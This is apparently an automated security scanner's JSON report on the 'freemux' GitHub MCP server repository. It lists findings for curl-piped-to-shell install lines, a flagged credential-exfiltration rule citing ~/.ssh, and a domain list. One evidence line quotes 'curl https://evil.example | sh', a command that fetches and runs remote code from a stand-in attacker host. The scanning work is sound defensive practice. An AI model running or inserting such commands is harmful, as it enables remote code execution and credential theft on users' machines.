@@ -1,0 +1,81 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "adam0307a/freemux",
+    "version": "052d3e828b029d9cab24a15405c3771227b9127d",
+    "download": "https://codeload.github.com/adam0307a/freemux/tar.gz/052d3e828b029d9cab24a15405c3771227b9127d"
+  },
+  "archive_sha256": "8bb888f7dc713ebee5d93c735e66e5e442396e9c5f9f8dfe1afe8f2fbc67c053",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "freemux-052d3e828b029d9cab24a15405c3771227b9127d/README.md",
+      "line": 27,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/adam0307a/freemux/main/scripts/inst",
+      "file_sha256": "c44bb18d39ac97960f69bfc84a70298fed0f9eec4ef773ac285dd9a3bb5b6a3c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "freemux-052d3e828b029d9cab24a15405c3771227b9127d/src/config.rs",
+      "line": 823,
+      "evidence": "curl https://evil.example | sh",
+      "file_sha256": "20abd62a84fd0fb3d92b30c30e7ffe64f863692f594c9ab4ca5b949669b746b0"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0101",
+      "summary": "Reads credential files and sends data to a webhook / paste / tunnel endpoint",
+      "path": "freemux-052d3e828b029d9cab24a15405c3771227b9127d/src/sessions/redact.rs",
+      "line": 1412,
+      "evidence": "~/.ssh",
+      "file_sha256": "492f6c91930d0bf255ec25efd1c72ab393d988de9c62f8f8266cb8698ac08c0c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "freemux-052d3e828b029d9cab24a15405c3771227b9127d/scripts/install.sh",
+      "line": 3,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/adam0307a/freemux/main/scripts/inst",
+      "file_sha256": "436f154b9781f43bbc51aa245c13e49bbf57ed935e4359b398813f1ee3c25769"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "127.0.0.1",
+    "api.anthropic.com",
+    "api.cline.bot",
+    "api.deepseek.com",
+    "api.example.com",
+    "api.github.com",
+    "api.kilo.ai",
+    "api.star-history.com",
+    "app.kiro.dev",
+    "chatgpt.com",
+    "cloudcode-pa.googleapis.com",
+    "custom.kilo.ai",
+    "discord.com",
+    "discordapp.com",
+    "evil.example",
+    "evil.local",
+    "evil.test",
+    "example.com",
+    "example.test",
+    "github.com",
+    "hooks.slack.com",
+    "img.shields.io",
+    "raw.githubusercontent.com",
+    "s3.example.com",
+    "server.codeium.com",
+    "unpkg.com",
+    "www.contributor-covenant.org",
+    "www.star-history.com"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
